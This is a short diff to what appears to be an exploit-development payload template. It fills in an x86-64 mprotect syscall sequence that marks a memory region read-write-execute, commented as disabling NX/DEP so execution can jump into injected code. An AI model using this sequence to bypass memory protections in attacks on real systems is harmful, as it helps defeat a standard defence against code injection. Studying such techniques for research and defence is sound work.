@@ -1,7 +1,8 @@
 ; mprotect(addr, len, PROT_READ|PROT_WRITE|PROT_EXEC) -> make a page RWX
 ; (disable NX/DEP on the target region, then jump into it)
+; addr/len are target-dependent; left blank so --output-payload shows <SET VALUE>.
 lc(rdi)          ; rdi <- addr    page-aligned base
 lc(rsi)          ; rsi <- len     region length
-lc(rdx)          ; rdx <- 7       PROT_READ|PROT_WRITE|PROT_EXEC
-lc(rax)          ; rax <- 10      mprotect
+lc(rdx, 7)       ; rdx <- 7       PROT_READ|PROT_WRITE|PROT_EXEC
+lc(rax, 10)      ; rax <- 10      mprotect
 raw([syscall], [], [], [rdi, rsi, rdx, rax])
